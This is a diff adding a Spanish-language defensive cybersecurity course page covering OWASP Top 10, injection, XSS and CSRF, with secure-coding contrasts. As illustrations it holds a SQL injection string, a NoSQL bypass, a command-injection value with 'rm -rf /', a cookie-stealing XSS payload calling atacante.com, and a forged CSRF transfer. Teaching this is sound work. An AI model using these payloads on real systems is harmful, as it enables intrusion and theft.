@@ -1,0 +1,1385 @@
+<!DOCTYPE html>
+<html lang="es" data-theme="dark">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Ciberseguridad — TechAcademy Pro</title>
+<style>
+@import url('https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@300;400;500;700&family=Syne:wght@400;600;700;800&family=Inter:wght@300;400;500;600&display=swap');
+
+:root[data-theme="dark"] {
+  --bg:#0a0a0f;--bg2:#0f0f1a;--bg3:#12121e;--bg4:#1a1a2e;
+  --border:#1e1e35;--border2:#2a2a4a;
+  --t1:#e8e8f0;--t2:#8888aa;--t3:#44445a;
+  --acc:#ff4757;--acc2:#ff6b81;
+  --green:#00e676;--orange:#ff6b35;--red:#ff4757;
+  --yellow:#ffd60a;--purple:#bf5af2;--cyan:#00d4ff;--blue:#3b82f6;
+  --code-bg:#0d0d1a;--code-border:#1a1a35;
+}
+:root[data-theme="light"] {
+  --bg:#f0f0f6;--bg2:#ffffff;--bg3:#ffffff;--bg4:#eaeaf4;
+  --border:#dddde8;--border2:#c0c0d8;
+  --t1:#0f0f1a;--t2:#555570;--t3:#aaaacc;
+  --acc:#cc2233;--acc2:#dd3344;
+  --green:#00aa55;--orange:#dd5500;--red:#cc2233;
+  --yellow:#bb8800;--purple:#8833cc;--cyan:#0088cc;--blue:#2563eb;
+  --code-bg:#1a1a2e;--code-border:#2a2a4a;
+}
+
+*,*::before,*::after{box-sizing:border-box;margin:0;padding:0}
+html{scroll-behavior:smooth}
+body{font-family:'Inter',sans-serif;background:var(--bg);color:var(--t1);line-height:1.7;display:flex}
+
+#toc{width:260px;min-height:100vh;background:var(--bg2);border-right:1px solid var(--border);position:fixed;top:0;left:0;bottom:0;overflow-y:auto;z-index:100;transition:transform .3s;display:flex;flex-direction:column}
+.toc-header{padding:18px 16px 12px;border-bottom:1px solid var(--border);position:sticky;top:0;background:var(--bg2);z-index:2}
+.toc-back{display:flex;align-items:center;gap:6px;font-size:12px;color:var(--t2);text-decoration:none;margin-bottom:10px;transition:color .15s}
+.toc-back:hover{color:var(--acc)}
+.toc-module-title{font-family:'Syne',sans-serif;font-size:15px;font-weight:800;color:var(--t1)}
+.toc-progress-wrap{margin-top:10px}
+.toc-progress-label{display:flex;justify-content:space-between;font-size:10px;color:var(--t3);margin-bottom:4px;font-family:'JetBrains Mono',monospace}
+.toc-progress-bar{height:3px;background:var(--border);border-radius:2px;overflow:hidden}
+.toc-progress-fill{height:100%;background:linear-gradient(90deg,var(--acc),var(--orange));border-radius:2px;transition:width .4s ease}
+.toc-list{padding:8px;flex:1}
+.toc-section{font-size:10px;font-weight:600;color:var(--t3);letter-spacing:1.2px;text-transform:uppercase;padding:10px 8px 4px}
+.toc-item{display:flex;align-items:center;gap:8px;padding:7px 10px;border-radius:7px;font-size:12.5px;color:var(--t2);cursor:pointer;text-decoration:none;transition:all .15s;margin-bottom:1px;position:relative}
+.toc-item:hover{background:var(--bg4);color:var(--t1)}
+.toc-item.active{background:rgba(255,71,87,.1);color:var(--acc)}
+.toc-item.active::before{content:'';position:absolute;left:0;top:20%;height:60%;width:3px;background:var(--acc);border-radius:0 3px 3px 0}
+.toc-check{width:14px;height:14px;flex-shrink:0;border:1.5px solid var(--border2);border-radius:3px;display:flex;align-items:center;justify-content:center;font-size:8px;color:transparent;transition:all .2s}
+.toc-item.done .toc-check{background:var(--green);border-color:var(--green);color:#fff}
+.toc-footer{padding:12px 16px;border-top:1px solid var(--border);display:flex;gap:8px}
+.toc-btn{flex:1;padding:6px;border-radius:6px;border:1px solid var(--border);background:var(--bg4);color:var(--t2);font-size:11px;cursor:pointer;font-family:inherit;transition:all .15s;text-align:center}
+.toc-btn:hover{border-color:var(--acc);color:var(--acc)}
+
+#main{margin-left:260px;flex:1;min-height:100vh}
+#topbar{position:sticky;top:0;z-index:50;background:var(--bg2);border-bottom:1px solid var(--border);padding:0 32px;height:52px;display:flex;align-items:center;justify-content:space-between}
+.topbar-left{display:flex;align-items:center;gap:10px}
+.breadcrumb{font-size:12px;color:var(--t2);font-family:'JetBrains Mono',monospace}
+.breadcrumb a{color:var(--acc);text-decoration:none}
+.topbar-right{display:flex;gap:8px}
+.tb-btn{background:var(--bg4);border:1px solid var(--border);border-radius:7px;padding:5px 12px;font-size:12px;color:var(--t2);cursor:pointer;font-family:inherit;transition:all .15s;display:flex;align-items:center;gap:5px;text-decoration:none}
+.tb-btn:hover{border-color:var(--acc);color:var(--t1)}
+.hamburger{display:none;background:none;border:none;cursor:pointer;color:var(--t2);font-size:20px}
+
+#content{max-width:900px;margin:0 auto;padding:40px 32px 80px}
+.module-hero{margin-bottom:48px;padding-bottom:32px;border-bottom:1px solid var(--border)}
+.module-hero-label{font-family:'JetBrains Mono',monospace;font-size:11px;color:var(--acc);letter-spacing:2px;text-transform:uppercase;margin-bottom:12px}
+.module-hero h1{font-family:'Syne',sans-serif;font-size:40px;font-weight:800;line-height:1.1;margin-bottom:16px;background:linear-gradient(135deg,var(--t1) 0%,var(--t2) 100%);-webkit-background-clip:text;-webkit-text-fill-color:transparent;background-clip:text}
+.module-hero p{font-size:16px;color:var(--t2);max-width:680px;line-height:1.7}
+.module-meta-row{display:flex;gap:16px;flex-wrap:wrap;margin-top:20px}
+.meta-chip{background:var(--bg4);border:1px solid var(--border);border-radius:20px;padding:4px 14px;font-size:12px;color:var(--t2);display:flex;align-items:center;gap:5px}
+
+.topic-section{margin-bottom:64px;scroll-margin-top:70px}
+.topic-section h2{font-family:'Syne',sans-serif;font-size:26px;font-weight:800;color:var(--t1);margin-bottom:8px;display:flex;align-items:center;gap:12px}
+.section-num{font-size:12px;color:var(--acc);font-family:'JetBrains Mono',monospace;background:rgba(255,71,87,.1);border:1px solid rgba(255,71,87,.2);border-radius:4px;padding:2px 8px}
+.topic-divider{height:1px;background:var(--border);margin-bottom:24px}
+h3{font-family:'Syne',sans-serif;font-size:18px;font-weight:700;color:var(--t1);margin:28px 0 12px}
+h4{font-size:14px;font-weight:600;color:var(--acc2);text-transform:uppercase;letter-spacing:.8px;margin:20px 0 8px;font-family:'JetBrains Mono',monospace}
+p{color:var(--t2);margin-bottom:14px;font-size:14.5px;line-height:1.8}
+strong{color:var(--t1);font-weight:600}
+em{color:var(--acc2);font-style:italic}
+ul,ol{color:var(--t2);padding-left:22px;margin-bottom:14px}
+li{margin-bottom:6px;font-size:14.5px;line-height:1.7}
+li::marker{color:var(--acc)}
+
+pre{background:var(--code-bg);border:1px solid var(--code-border);border-radius:10px;padding:20px 22px;overflow-x:auto;margin:16px 0 20px;position:relative;font-size:13px;line-height:1.7}
+pre::before{content:attr(data-lang);position:absolute;top:10px;right:14px;font-size:10px;color:var(--t3);font-family:'JetBrains Mono',monospace;text-transform:uppercase;letter-spacing:1px}
+code{font-family:'JetBrains Mono',monospace;font-size:13px}
+p code,li code{background:var(--bg4);border:1px solid var(--border);border-radius:4px;padding:1px 6px;font-size:12.5px;color:var(--cyan)}
+
+.kw{color:#c792ea}.ty{color:#82aaff}.fn{color:#82aaff}
+.st{color:#c3e88d}.cm{color:#546e7a;font-style:italic}
+.nm{color:#f78c6c}.op{color:#89ddff}.bool{color:#ff9cac}
+
+.box{border-radius:10px;padding:16px 20px;margin:16px 0 20px;border-left:3px solid;font-size:14px}
+.box-info{background:rgba(59,130,246,.07);border-color:var(--blue)}
+.box-warn{background:rgba(255,107,53,.07);border-color:var(--orange)}
+.box-danger{background:rgba(255,71,87,.07);border-color:var(--red)}
+.box-success{background:rgba(0,230,118,.07);border-color:var(--green)}
+.box-note{background:rgba(0,212,255,.07);border-color:var(--cyan)}
+.box-title{font-weight:700;font-size:12px;text-transform:uppercase;letter-spacing:.8px;margin-bottom:6px;font-family:'JetBrains Mono',monospace}
+.box-info .box-title{color:var(--blue)}
+.box-warn .box-title{color:var(--orange)}
+.box-danger .box-title{color:var(--red)}
+.box-success .box-title{color:var(--green)}
+.box-note .box-title{color:var(--cyan)}
+
+.diagram{background:var(--bg3);border:1px solid var(--border);border-radius:10px;padding:24px;margin:20px 0;overflow-x:auto}
+.diagram-title{font-size:11px;color:var(--t3);text-transform:uppercase;letter-spacing:1.5px;margin-bottom:16px;font-family:'JetBrains Mono',monospace}
+
+table{width:100%;border-collapse:collapse;margin:16px 0 20px;font-size:13.5px}
+th{background:var(--bg4);border:1px solid var(--border);padding:10px 14px;text-align:left;font-weight:600;color:var(--t1);font-family:'Syne',sans-serif;font-size:13px}
+td{border:1px solid var(--border);padding:9px 14px;color:var(--t2);vertical-align:top}
+tr:hover td{background:var(--bg4)}
+td code{font-size:12px}
+
+.interview-grid{display:grid;grid-template-columns:1fr 1fr;gap:12px;margin:16px 0}
+.iq-card{background:var(--bg3);border:1px solid var(--border);border-radius:8px;padding:14px;cursor:pointer;transition:border-color .2s}
+.iq-card:hover{border-color:var(--border2)}
+.iq-q{font-size:13px;color:var(--t1);font-weight:500;margin-bottom:0}
+.iq-a{font-size:12.5px;color:var(--t2);margin-top:8px;display:none;line-height:1.6}
+.iq-card.open .iq-a{display:block}
+.iq-card.open{border-color:var(--acc)}
+.iq-toggle{font-size:10px;color:var(--acc);margin-top:6px;display:block}
+
+.check-list{background:var(--bg3);border:1px solid var(--border);border-radius:10px;padding:16px 20px;margin:16px 0}
+.check-list-title{font-size:12px;font-weight:600;color:var(--t2);text-transform:uppercase;letter-spacing:.8px;margin-bottom:12px}
+.check-list ul{list-style:none;padding:0;margin:0}
+.check-list li{display:flex;align-items:flex-start;gap:8px;padding:6px 0;border-bottom:1px solid var(--border);font-size:13px;margin:0}
+.check-list li:last-child{border-bottom:none}
+.check-list li::before{display:none}
+.cl-icon{flex-shrink:0;margin-top:1px}
+
+/* OWASP grid */
+.owasp-grid{display:flex;flex-direction:column;gap:8px;margin:16px 0}
+.owasp-item{display:flex;gap:14px;align-items:flex-start;background:var(--bg3);border:1px solid var(--border);border-radius:8px;padding:12px 16px}
+.owasp-rank{font-family:'JetBrains Mono',monospace;font-weight:700;font-size:18px;color:var(--acc);min-width:34px}
+.owasp-content{flex:1}
+.owasp-title{font-weight:700;color:var(--t1);font-size:13.5px;margin-bottom:3px}
+.owasp-desc{font-size:12.5px;color:var(--t2)}
+
+/* TLS handshake */
+.handshake{font-family:'JetBrains Mono',monospace;font-size:11.5px}
+.hs-row{display:flex;align-items:center;gap:10px;margin-bottom:8px}
+.hs-arrow{flex:1;text-align:center;position:relative}
+.hs-arrow-line{height:1px;background:var(--border2);position:relative;top:8px}
+.hs-arrow-label{background:var(--bg3);padding:0 8px;position:relative;color:var(--cyan)}
+.hs-client,.hs-server{width:60px;text-align:center;color:var(--t2);font-weight:700}
+
+::-webkit-scrollbar{width:5px;height:5px}
+::-webkit-scrollbar-track{background:transparent}
+::-webkit-scrollbar-thumb{background:var(--border2);border-radius:3px}
+
+@media(max-width:960px){
+  #toc{transform:translateX(-100%)}
+  #toc.open{transform:translateX(0)}
+  #main{margin-left:0}
+  .hamburger{display:block}
+  #content{padding:24px 20px 60px}
+  .interview-grid{grid-template-columns:1fr}
+  .module-hero h1{font-size:28px}
+}
+#toc-overlay{display:none;position:fixed;inset:0;background:rgba(0,0,0,.5);z-index:99}
+@media(max-width:960px){#toc-overlay.show{display:block}}
+:target{scroll-margin-top:70px}
+</style>
+</head>
+<body>
+
+<aside id="toc">
+  <div class="toc-header">
+    <a href="../index.html" class="toc-back">← Volver al Dashboard</a>
+    <div class="toc-module-title">🛡️ Ciberseguridad</div>
+    <div class="toc-progress-wrap">
+      <div class="toc-progress-label"><span>Progreso</span><span id="toc-pct">0%</span></div>
+      <div class="toc-progress-bar"><div class="toc-progress-fill" id="toc-fill"></div></div>
+    </div>
+  </div>
+  <nav class="toc-list">
+    <div class="toc-section">Vulnerabilidades Web</div>
+    <a class="toc-item" href="#owasp" data-id="t1"><div class="toc-check">✓</div>OWASP Top 10</a>
+    <a class="toc-item" href="#injection" data-id="t2"><div class="toc-check">✓</div>Injection (SQL, NoSQL, Command)</a>
+    <a class="toc-item" href="#xss" data-id="t3"><div class="toc-check">✓</div>XSS — Cross-Site Scripting</a>
+    <a class="toc-item" href="#csrf" data-id="t4"><div class="toc-check">✓</div>CSRF</a>
+
+    <div class="toc-section">Criptografía</div>
+    <a class="toc-item" href="#cripto" data-id="t5"><div class="toc-check">✓</div>Criptografía — Simétrica y Asimétrica</a>
+    <a class="toc-item" href="#hashes" data-id="t6"><div class="toc-check">✓</div>Hashes y Almacenamiento de Contraseñas</a>
+    <a class="toc-item" href="#pki" data-id="t7"><div class="toc-check">✓</div>PKI y Certificados</a>
+    <a class="toc-item" href="#tls" data-id="t8"><div class="toc-check">✓</div>TLS — Transport Layer Security</a>
+
+    <div class="toc-section">Autenticación</div>
+    <a class="toc-item" href="#oauth-sec" data-id="t9"><div class="toc-check">✓</div>OAuth2 — Seguridad</a>
+    <a class="toc-item" href="#jwt-sec" data-id="t10"><div class="toc-check">✓</div>JWT — Vulnerabilidades</a>
+    <a class="toc-item" href="#mfa" data-id="t11"><div class="toc-check">✓</div>MFA y 2FA</a>
+
+    <div class="toc-section">Threat Modeling</div>
+    <a class="toc-item" href="#threat-modeling" data-id="t12"><div class="toc-check">✓</div>Threat Modeling</a>
+    <a class="toc-item" href="#stride" data-id="t13"><div class="toc-check">✓</div>STRIDE</a>
+
+    <div class="toc-section">Hardening</div>
+    <a class="toc-item" href="#hardening" data-id="t14"><div class="toc-check">✓</div>Hardening de Infraestructura</a>
+    <a class="toc-item" href="#seguridad-backend" data-id="t15"><div class="toc-check">✓</div>Seguridad Backend</a>
+    <a class="toc-item" href="#seguridad-api" data-id="t16"><div class="toc-check">✓</div>Seguridad de APIs</a>
+    <a class="toc-item" href="#seguridad-db" data-id="t17"><div class="toc-check">✓</div>Seguridad de Bases de Datos</a>
+
+    <div class="toc-section">Operaciones</div>
+    <a class="toc-item" href="#secrets" data-id="t18"><div class="toc-check">✓</div>Gestión de Secretos</a>
+    <a class="toc-item" href="#auditoria-sec" data-id="t19"><div class="toc-check">✓</div>Checklist de Auditoría</a>
+    <a class="toc-item" href="#interviews" data-id="t20"><div class="toc-check">✓</div>Preguntas de Entrevista</a>
+  </nav>
+  <div class="toc-footer">
+    <button class="toc-btn" onclick="toggleTheme()">🌙 Tema</button>
+    <button class="toc-btn" onclick="markAllDone()">✅ Todo</button>
+    <button class="toc-btn" onclick="resetProgress()">↺ Reset</button>
+  </div>
+</aside>
+
+<div id="toc-overlay" onclick="closeToc()"></div>
+
+<main id="main">
+  <header id="topbar">
+    <div class="topbar-left">
+      <button class="hamburger" onclick="openToc()">☰</button>
+      <div class="breadcrumb"><a href="../index.html">TechAcademy</a> › Ciberseguridad</div>
+    </div>
+    <div class="topbar-right">
+      <button class="tb-btn" onclick="toggleTheme()">🌙</button>
+      <a href="../index.html" class="tb-btn">← Dashboard</a>
+    </div>
+  </header>
+
+  <div id="content">
+
+    <div class="module-hero">
+      <div class="module-hero-label">Módulo 05 — Seguridad Defensiva</div>
+      <h1>Ciberseguridad</h1>
+      <p>Enfoque exclusivamente defensivo: cómo proteger aplicaciones, APIs, bases de datos e infraestructura. OWASP Top 10, criptografía aplicada, PKI, TLS, threat modeling y hardening de sistemas en producción.</p>
+      <div class="module-meta-row">
+        <span class="meta-chip">📖 20 temas</span>
+        <span class="meta-chip">⏱️ ~50 horas</span>
+        <span class="meta-chip">🎯 Defensivo</span>
+        <span class="meta-chip">🔧 OWASP 2021 / TLS 1.3</span>
+      </div>
+    </div>
+
+    <!-- ══════════════════════════════════════ -->
+    <!-- 1. OWASP TOP 10 -->
+    <!-- ══════════════════════════════════════ -->
+    <section class="topic-section" id="owasp">
+      <h2><span class="section-num">01</span>OWASP Top 10</h2>
+      <div class="topic-divider"></div>
+
+      <p>El <strong>OWASP Top 10</strong> (Open Worldwide Application Security Project) es la lista de referencia de los riesgos de seguridad más críticos en aplicaciones web, actualizada periódicamente con datos reales de la industria. La versión 2021 es la más reciente ampliamente adoptada.</p>
+
+      <div class="owasp-grid">
+        <div class="owasp-item">
+          <div class="owasp-rank">A01</div>
+          <div class="owasp-content">
+            <div class="owasp-title">Broken Access Control</div>
+            <div class="owasp-desc">Fallos en la verificación de permisos: un usuario accede a recursos que no debería (IDOR, escalado de privilegios, bypass de autorización en endpoints).</div>
+          </div>
+        </div>
+        <div class="owasp-item">
+          <div class="owasp-rank">A02</div>
+          <div class="owasp-content">
+            <div class="owasp-title">Cryptographic Failures</div>
+            <div class="owasp-desc">Datos sensibles sin cifrar en tránsito o reposo, algoritmos débiles (MD5, SHA1 para passwords), claves hardcodeadas, certificados mal validados.</div>
+          </div>
+        </div>
+        <div class="owasp-item">
+          <div class="owasp-rank">A03</div>
+          <div class="owasp-content">
+            <div class="owasp-title">Injection</div>
+            <div class="owasp-desc">SQL Injection, NoSQL Injection, Command Injection, LDAP Injection. Datos no confiables interpretados como código/comandos por el intérprete.</div>
+          </div>
+        </div>
+        <div class="owasp-item">
+          <div class="owasp-rank">A04</div>
+          <div class="owasp-content">
+            <div class="owasp-title">Insecure Design</div>
+            <div class="owasp-desc">Fallos de diseño que ninguna implementación perfecta puede arreglar — falta de threat modeling, flujos de negocio sin controles de seguridad.</div>
+          </div>
+        </div>
+        <div class="owasp-item">
+          <div class="owasp-rank">A05</div>
+          <div class="owasp-content">
+            <div class="owasp-title">Security Misconfiguration</div>
+            <div class="owasp-desc">Configuraciones por defecto inseguras, mensajes de error verbosos, headers de seguridad faltantes, servicios innecesarios habilitados.</div>
+          </div>
+        </div>
+        <div class="owasp-item">
+          <div class="owasp-rank">A06</div>
+          <div class="owasp-content">
+            <div class="owasp-title">Vulnerable and Outdated Components</div>
+            <div class="owasp-desc">Dependencias con CVEs conocidos sin actualizar (librerías, frameworks, sistemas operativos, imágenes de contenedores obsoletas).</div>
+          </div>
+        </div>
+        <div class="owasp-item">
+          <div class="owasp-rank">A07</div>
+          <div class="owasp-content">
+            <div class="owasp-title">Identification and Authentication Failures</div>
+            <div class="owasp-desc">Contraseñas débiles permitidas, sesiones que no expiran, falta de rate limiting en login, recuperación de cuenta insegura.</div>
+          </div>
+        </div>
+        <div class="owasp-item">
+          <div class="owasp-rank">A08</div>
+          <div class="owasp-content">
+            <div class="owasp-title">Software and Data Integrity Failures</div>
+            <div class="owasp-desc">Actualizaciones sin verificación de firma, deserialización insegura, dependencias de CDN sin Subresource Integrity (SRI).</div>
+          </div>
+        </div>
+        <div class="owasp-item">
+          <div class="owasp-rank">A09</div>
+          <div class="owasp-content">
+            <div class="owasp-title">Security Logging and Monitoring Failures</div>
+            <div class="owasp-desc">Eventos de seguridad no registrados, logs sin monitoreo activo, sin alertas ante actividad sospechosa, sin capacidad de respuesta a incidentes.</div>
+          </div>
+        </div>
+        <div class="owasp-item">
+          <div class="owasp-rank">A10</div>
+          <div class="owasp-content">
+            <div class="owasp-title">Server-Side Request Forgery (SSRF)</div>
+            <div class="owasp-desc">La aplicación hace requests a URLs controladas por el atacante, permitiendo acceso a recursos internos (metadata de cloud, servicios internos).</div>
+          </div>
+        </div>
+      </div>
+
+    </section>
+
+    <!-- ══════════════════════════════════════ -->
+    <!-- 2. INJECTION -->
+    <!-- ══════════════════════════════════════ -->
+    <section class="topic-section" id="injection">
+      <h2><span class="section-num">02</span>Injection (SQL, NoSQL, Command)</h2>
+      <div class="topic-divider"></div>
+
+      <p>Los ataques de <strong>injection</strong> ocurren cuando datos no confiables se concatenan directamente en un comando interpretado (SQL, shell, LDAP). El atacante manipula el input para alterar la lógica del comando original.</p>
+
+      <h3>SQL Injection</h3>
+<pre data-lang="C#"><code><span class="cm">// ❌ VULNERABLE: concatenación directa</span>
+<span class="kw">string</span> query = $<span class="st">"SELECT * FROM usuarios WHERE email = '{email}'"</span>;
+<span class="cm">// Si email = "' OR '1'='1' --"</span>
+<span class="cm">// Query resultante: SELECT * FROM usuarios WHERE email = '' OR '1'='1' --'</span>
+<span class="cm">// Devuelve TODOS los usuarios, ignorando el filtro</span>
+
+<span class="cm">// ✅ SEGURO: parámetros (prepared statements)</span>
+<span class="kw">var</span> resultado = <span class="kw">await</span> connection.<span class="fn">QueryAsync</span>(
+    <span class="st">"SELECT * FROM usuarios WHERE email = @Email"</span>,
+    <span class="kw">new</span> { Email = email });
+
+<span class="cm">// ✅ SEGURO con EF Core: LINQ siempre parametriza</span>
+<span class="kw">var</span> usuario = <span class="kw">await</span> _context.Usuarios
+    .<span class="fn">FirstOrDefaultAsync</span>(u => u.Email == email);
+
+<span class="cm">// ⚠️ CUIDADO: incluso con EF Core, FromSqlRaw es vulnerable si concatenas</span>
+<span class="cm">// ❌ _context.Usuarios.FromSqlRaw($"SELECT * FROM usuarios WHERE email = '{email}'")</span>
+<span class="cm">// ✅ _context.Usuarios.FromSqlInterpolated($"SELECT * FROM usuarios WHERE email = {email}")</span></code></pre>
+
+      <h3>NoSQL Injection</h3>
+<pre data-lang="javascript"><code><span class="cm">// ❌ VULNERABLE: operadores MongoDB inyectados desde el body</span>
+<span class="kw">const</span> usuario = <span class="kw">await</span> db.<span class="fn">collection</span>(<span class="st">"usuarios"</span>).<span class="fn">findOne</span>({
+    email: req.body.email,
+    password: req.body.password  <span class="cm">// si password = {"$gt": ""} → bypass</span>
+});
+
+<span class="cm">// ✅ SEGURO: validar tipos explícitamente antes de usar en queries</span>
+<span class="kw">if</span> (<span class="kw">typeof</span> req.body.email !== <span class="st">"string"</span> ||
+    <span class="kw">typeof</span> req.body.password !== <span class="st">"string"</span>) {
+    <span class="kw">return</span> res.<span class="fn">status</span>(<span class="nm">400</span>).<span class="fn">send</span>(<span class="st">"Datos inválidos"</span>);
+}</code></pre>
+
+      <h3>Command Injection</h3>
+<pre data-lang="C#"><code><span class="cm">// ❌ VULNERABLE: ejecutar comando del sistema con input del usuario</span>
+<span class="ty">Process</span>.<span class="fn">Start</span>(<span class="st">"convert"</span>, $<span class="st">"{archivoUsuario} output.png"</span>);
+<span class="cm">// Si archivoUsuario = "imagen.jpg; rm -rf /" → ejecuta comandos arbitrarios</span>
+
+<span class="cm">// ✅ SEGURO: usar argumentos sin shell, validar entrada estrictamente</span>
+<span class="kw">var</span> startInfo = <span class="kw">new</span> <span class="ty">ProcessStartInfo</span>
+{
+    FileName = <span class="st">"convert"</span>,
+    ArgumentList = { archivoValidado, <span class="st">"output.png"</span> },  <span class="cm">// sin interpretación de shell</span>
+    UseShellExecute = <span class="bool">false</span>
+};</code></pre>
+
+      <div class="box box-success">
+        <div class="box-title">✅ Defensa en Profundidad contra Injection</div>
+        <ul style="margin:0">
+          <li><strong>Parametrización siempre</strong>: nunca concatenar input del usuario en queries/comandos.</li>
+          <li><strong>Whitelist de validación</strong>: validar formato esperado (regex, tipos) antes de procesar.</li>
+          <li><strong>Principio de mínimo privilegio</strong>: el usuario de BD de la aplicación no debe tener permisos DROP/ALTER.</li>
+          <li><strong>ORM correctamente usado</strong>: EF Core, Dapper con parámetros previenen la mayoría de SQLi automáticamente.</li>
+          <li><strong>WAF (Web Application Firewall)</strong>: capa adicional que detecta patrones de ataque conocidos.</li>
+        </ul>
+      </div>
+
+    </section>
+
+    <!-- ══════════════════════════════════════ -->
+    <!-- 3. XSS -->
+    <!-- ══════════════════════════════════════ -->
+    <section class="topic-section" id="xss">
+      <h2><span class="section-num">03</span>XSS — Cross-Site Scripting</h2>
+      <div class="topic-divider"></div>
+
+      <p><strong>XSS</strong> permite a un atacante inyectar JavaScript que se ejecuta en el navegador de otros usuarios. Hay tres tipos principales: <strong>Reflected</strong> (el script viene en la URL/request y se refleja en la respuesta), <strong>Stored</strong> (el script se guarda en la BD y se sirve a todos los usuarios que ven ese contenido), y <strong>DOM-based</strong> (la vulnerabilidad está en JavaScript del lado cliente que manipula el DOM de forma insegura).</p>
+
+<pre data-lang="html"><code><span class="cm">&lt;!-- ❌ VULNERABLE: insertar HTML del usuario sin escapar --&gt;</span>
+&lt;div&gt;Bienvenido, <span class="op">{{</span>nombreUsuario<span class="op">}}</span>&lt;/div&gt;
+<span class="cm">&lt;!-- Si nombreUsuario = "&lt;script&gt;fetch('http://atacante.com/steal?c='+document.cookie)&lt;/script&gt;" --&gt;</span>
+<span class="cm">&lt;!-- el script se ejecuta y roba la cookie de sesión --&gt;</span>
+
+<span class="cm">&lt;!-- ✅ SEGURO: la mayoría de frameworks modernos escapan por defecto --&gt;</span>
+<span class="cm">&lt;!-- React: {nombreUsuario} se escapa automáticamente --&gt;</span>
+<span class="cm">&lt;!-- Razor (.NET): @nombreUsuario se escapa automáticamente --&gt;</span>
+<span class="cm">&lt;!-- Angular: {{nombreUsuario}} se escapa automáticamente --&gt;</span>
+
+<span class="cm">&lt;!-- ⚠️ PELIGRO: bypasear el escape automático --&gt;</span>
+<span class="cm">&lt;!-- React: dangerouslySetInnerHTML --&gt;</span>
+<span class="cm">&lt;!-- Angular: [innerHTML] o bypassSecurityTrustHtml --&gt;</span>
+<span class="cm">&lt;!-- Razor: @Html.Raw() --&gt;</span></code></pre>
+
+      <h3>Content Security Policy (CSP)</h3>
+      <p>El header <code>Content-Security-Policy</code> es la defensa más robusta contra XSS: instruye al navegador sobre qué fuentes de scripts, estilos e imágenes son confiables, bloqueando la ejecución de scripts inline no autorizados.</p>
+
+<pre data-lang="C#"><code><span class="cm">// Middleware ASP.NET Core para añadir CSP</span>
+app.<span class="fn">Use</span>(<span class="kw">async</span> (context, next) =>
+{
+    context.Response.Headers.<span class="fn">Append</span>(<span class="st">"Content-Security-Policy"</span>,
+        <span class="st">"default-src 'self'; "</span> +
+        <span class="st">"script-src 'self' https://cdn.confiable.com; "</span> +
+        <span class="st">"style-src 'self' 'unsafe-inline'; "</span> +
+        <span class="st">"img-src 'self' data: https:; "</span> +
+        <span class="st">"object-src 'none'; "</span> +
+        <span class="st">"frame-ancestors 'none';"</span>);
+
+    context.Response.Headers.<span class="fn">Append</span>(<span class="st">"X-Content-Type-Options"</span>, <span class="st">"nosniff"</span>);
+    context.Response.Headers.<span class="fn">Append</span>(<span class="st">"X-Frame-Options"</span>, <span class="st">"DENY"</span>);
+    context.Response.Headers.<span class="fn">Append</span>(<span class="st">"Referrer-Policy"</span>, <span class="st">"strict-origin-when-cross-origin"</span>);
+
+    <span class="kw">await</span> next();
+});</code></pre>
+
+      <h3>HttpOnly y Secure Cookies</h3>
+<pre data-lang="C#"><code><span class="cm">// Configurar cookies seguras contra robo via XSS</span>
+builder.Services.<span class="fn">ConfigureApplicationCookie</span>(options =>
+{
+    options.Cookie.HttpOnly = <span class="bool">true</span>;       <span class="cm">// JavaScript NO puede leer la cookie</span>
+    options.Cookie.SecurePolicy = <span class="ty">CookieSecurePolicy</span>.Always;  <span class="cm">// solo HTTPS</span>
+    options.Cookie.SameSite = <span class="ty">SameSiteMode</span>.Strict;            <span class="cm">// previene CSRF</span>
+});</code></pre>
+
+    </section>
+
+    <!-- ══════════════════════════════════════ -->
+    <!-- 4. CSRF -->
+    <!-- ══════════════════════════════════════ -->
+    <section class="topic-section" id="csrf">
+      <h2><span class="section-num">04</span>CSRF — Cross-Site Request Forgery</h2>
+      <div class="topic-divider"></div>
+
+      <p><strong>CSRF</strong> engaña al navegador de una víctima autenticada para que envíe una petición no deseada a una aplicación en la que tiene sesión activa. El navegador incluye automáticamente las cookies de sesión, haciendo que la petición parezca legítima.</p>
+
+<pre data-lang="html"><code><span class="cm">&lt;!-- Sitio malicioso: el navegador de la víctima envía esta petición --&gt;</span>
+<span class="cm">&lt;!-- automáticamente con las cookies de banco.com si la víctima tiene sesión activa --&gt;</span>
+&lt;img src="https://banco.com/transferir?destino=atacante&amp;monto=10000" /&gt;</code></pre>
+
+      <h3>Defensas contra CSRF</h3>
+<pre data-lang="C#"><code><span class="cm">// 1. Anti-forgery tokens (Synchronizer Token Pattern)</span>
+builder.Services.<span class="fn">AddAntiforgery</span>(options =>
+{
+    options.HeaderName = <span class="st">"X-CSRF-TOKEN"</span>;
+});
+
+<span class="cm">// En el Controller</span>
+[<span class="at">ValidateAntiForgeryToken</span>]
+[<span class="at">HttpPost</span>]
+<span class="kw">public</span> <span class="ty">IActionResult</span> <span class="fn">TransferirFondos</span>(<span class="ty">TransferenciaDto</span> dto) { <span class="cm">/* ... */</span> }
+
+<span class="cm">// 2. SameSite cookies — la defensa moderna más efectiva</span>
+<span class="cm">// SameSite=Strict: la cookie NUNCA se envía en requests cross-site</span>
+<span class="cm">// SameSite=Lax: se envía en navegación normal pero no en POST cross-site</span>
+options.Cookie.SameSite = <span class="ty">SameSiteMode</span>.Strict;
+
+<span class="cm">// 3. Verificar el header Origin/Referer en operaciones sensibles</span>
+<span class="kw">var</span> origin = context.Request.Headers[<span class="st">"Origin"</span>].<span class="fn">ToString</span>();
+<span class="kw">if</span> (origin != <span class="st">"https://miapp.com"</span>)
+    <span class="kw">return</span> <span class="fn">Forbid</span>();</code></pre>
+
+      <div class="box box-note">
+        <div class="box-title">💡 APIs con JWT en header son inmunes a CSRF clásico</div>
+        <p style="margin:0">CSRF explota el envío automático de cookies. Si tu API usa JWT en el header <code>Authorization</code> (no en cookies), el navegador no lo añade automáticamente a requests forjados desde otro sitio. Esto es una de las razones por las que SPAs con JWT en localStorage/memoria son comúnmente inmunes a CSRF clásico — pero cuidado, se vuelven más expuestas a XSS si el token está accesible por JavaScript.</p>
+      </div>
+
+    </section>
+
+    <!-- ══════════════════════════════════════ -->
+    <!-- 5. CRIPTOGRAFÍA -->
+    <!-- ══════════════════════════════════════ -->
+    <section class="topic-section" id="cripto">
+      <h2><span class="section-num">05</span>Criptografía — Simétrica y Asimétrica</h2>
+      <div class="topic-divider"></div>
+
+      <h3>Criptografía Simétrica</h3>
